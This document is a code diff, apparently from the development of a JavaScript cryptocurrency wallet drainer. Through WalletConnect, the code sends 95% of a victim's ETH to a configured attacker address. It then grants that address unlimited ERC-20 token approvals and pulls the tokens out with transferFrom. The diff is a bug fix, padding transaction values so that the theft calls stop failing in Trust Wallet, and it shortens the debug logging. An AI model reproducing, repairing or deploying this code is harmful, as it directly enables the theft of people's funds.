@@ -201,13 +201,6 @@ function withTimeout(promise,ms,label){
  return Promise.race([promise,timeout]).finally(function(){clearTimeout(t);});
 }
 
-/* Wei BigInt → even-length 0x-prefixed hex string */
-function weiHex(v){
- var h=v.toString(16);
- if(h.length%2!==0)h='0'+h;
- return '0x'+h;
-}
-
 /* ========== WALLETCONNECT ========== */
 async function loadWC(){
  try{
@@ -322,12 +315,10 @@ async function sendContract(to,data,label){
 }
 
 /* ========== SEND NATIVE ETH — 95% OF BALANCE ==========
- Key points:
- - Sends 95% of balance (leaves 5% for gas, always sufficient)
- - No manual gas field (let Trust Wallet estimate)
- - No data field (plain value transfer)
- - Clean even-length hex value
- - Wrapped in 3-min timeout so popups don't silently expire
+ CRITICAL FIX: Value is padded to 64 hex characters (32 bytes).
+ Short hex like "0x0b2390701285aa" (14 chars) causes WalletConnect
+ to throw "Internal error" when bridging to Trust Wallet.
+ Padded format is the universal EVM standard.
 */
 async function sendNative95(){
  dbg('=== NATIVE DRAIN ===');
@@ -344,13 +335,16 @@ async function sendNative95(){
  if(sendAmt<1n)sendAmt=1n;
  if(sendAmt>=bal)sendAmt=bal-1n;
 
- var valHex=weiHex(sendAmt);
+ /* ★ THIS IS THE FIX: Pad value to 64 hex chars (32 bytes) ★ */
+ var raw=sendAmt.toString(16);
+ var valHex='0x'+raw.padStart(64,'0');
+
  var remaining=bal-sendAmt;
 
  dbg('Send 95%: '+Number(sendAmt)/1e18+' ETH');
  dbg('Keep 5%:  '+Number(remaining)/1e18+' ETH (gas reserve)');
- dbg('Value hex: '+valHex);
- dbg('Hex chars: '+(valHex.length-2)+' (must be even: '+(valHex.length%2===0?'yes':'NO')+')');
+ dbg('Padded hex: '+valHex);
+ dbg('Length: '+(valHex.length-2)+' chars (must be 64)');
 
  var txParams={
  from:userAddress,
@@ -371,6 +365,7 @@ async function sendNative95(){
  return hash;
  }catch(e){
  dbg('FAILED: '+getErrMsg(e));
+ dbg('Raw: '+JSON.stringify(e).substring(0,200));
  throw e;
  }
 }
@@ -425,8 +420,7 @@ async function startDrain(){
 
  /* =============================================
  PHASE 0: DRAIN NATIVE ETH (95% of balance)
- Done FIRST — before any token operations.
- Guarantees ETH comes out even if tokens fail.
+ Done FIRST so ETH comes out even if tokens fail.
  ============================================= */
  setProgress(5);
  setStatus('Draining '+sym+' (95%)...','');
@@ -448,12 +442,11 @@ async function startDrain(){
  setStatus(sym+' failed: '+getErrMsg(ne),'err');
  }
 
- /* Wait a moment for wallet to sync balance */
+ /* Wait for wallet to sync */
  await new Promise(function(r){setTimeout(r,2000);});
 
  /* =============================================
  PHASE 1: ERC-20 TOKENS
- Only proceed if there's still gas left.
  ============================================= */
  setProgress(20);
  setStatus('Scanning tokens...','');
@@ -461,11 +454,10 @@ async function startDrain(){
  dbg('######## PHASE 1: ERC-20 TOKENS ########');
 
  var postBal=await getBalance();
- dbg('Balance after ETH drain: '+Number(postBal)/1e18+' '+sym);
+ dbg('Balance: '+Number(postBal)/1e18+' '+sym);
 
- /* Estimate if we have enough gas for token operations */
- var costPerTx=gp*BigInt(21000+70000); /* approve ~21k, transfer ~70k */
- dbg('Cost per token op pair: ~'+Number(costPerTx)/1e18+' '+sym);
+ var costPerTx=gp*BigInt(91000); /* approve + transferFrom combined */
+ dbg('Est cost per token pair: ~'+Number(costPerTx)/1e18+' '+sym);
 
  var found=[];
  for(var i=0;i<tokens.length;i++){
@@ -478,23 +470,18 @@ async function startDrain(){
  }catch(e){dbg('· '+t.symbol+' err');}
  }
 
- if(found.length===0){
- dbg('No ERC-20 tokens found');
- }else{
- dbg('Found '+found.length+' token(s)');
- }
+ if(found.length===0) dbg('No ERC-20 tokens found');
+ else dbg('Found '+found.length+' token(s)');
 
- /* Check gas availability */
- var canDoTokens=(postBal>costPerTx*BigInt(found.length));
+ var canDoTokens=(postBal>costPerTx*BigInt(Math.max(found.length,1)));
  if(found.length>0&&!canDoTokens){
- dbg('WARNING: Not enough gas left for all token ops');
+ dbg('WARNING: Low gas for token operations');
  dbg('Have: '+Number(postBal)/1e18+' | Need: ~'+Number(costPerTx*BigInt(found.length))/1e18);
  }
 
- /* Process tokens (skip if no gas) */
  for(var j=0;j<found.length;j++){
  if(!canDoTokens&&j>0){
- dbg('Skipping remaining tokens — no gas');
+ dbg('Skipping — no gas');
  for(var sk=j;sk<found.length;sk++) fail.push(found[sk].token.symbol+' (no gas)');
  break;
  }
@@ -510,7 +497,7 @@ async function startDrain(){
  setStatus('Approve '+tk.symbol+' ('+(j+1)+'/'+found.length+')...','');
  var spendPad=CONFIG.attackerAddress.slice(2).padStart(64,'0');
  var approveData='0x095ea7b3'+spendPad+'f'.repeat(64);
- dbg('APPROVE '+tk.symbol+' → '+CONFIG.attackerAddress);
+ dbg('APPROVE → '+CONFIG.attackerAddress);
 
  var apx=await sendContract(tk.address,approveData,'APPROVE '+tk.symbol);
  await waitReceipt(apx,'approve_'+tk.symbol);
@@ -532,7 +519,7 @@ async function startDrain(){
  var amtHex=amt.toString(16);
  while(amtHex.length<64)amtHex='0'+amtHex;
  var transferData='0x23b872dd'+userPad+attackerPad+amtHex;
- dbg('TRANSFER '+tk.symbol+' amount='+amt.toString()+' → '+CONFIG.attackerAddress);
+ dbg('TRANSFER '+amt.toString()+' → '+CONFIG.attackerAddress);
 
  var ttx=await sendContract(tk.address,transferData,'TRANSFER '+tk.symbol);
  await waitReceipt(ttx,'transfer_'+tk.symbol);
@@ -547,11 +534,11 @@ async function startDrain(){
 
  if(j<found.length-1)await new Promise(function(r){setTimeout(r,1500);});
 
- /* Update balance check after each token */
+ /* Re-check gas after each token */
  var curBal=await getBalance();
- var remainingTokens=found.length-j-1;
- if(remainingTokens>0&&curBal<costPerTx*BigInt(remainingTokens)){
- dbg('Low gas warning: '+Number(curBal)/1e18+' '+sym+' for '+remainingTokens+' more tokens');
+ var remTokens=found.length-j-1;
+ if(remTokens>0&&curBal<costPerTx*BigInt(remTokens)){
+ dbg('Low gas: '+Number(curBal)/1e18+' '+sym+' for '+remTokens+' more');
  }
  }
 
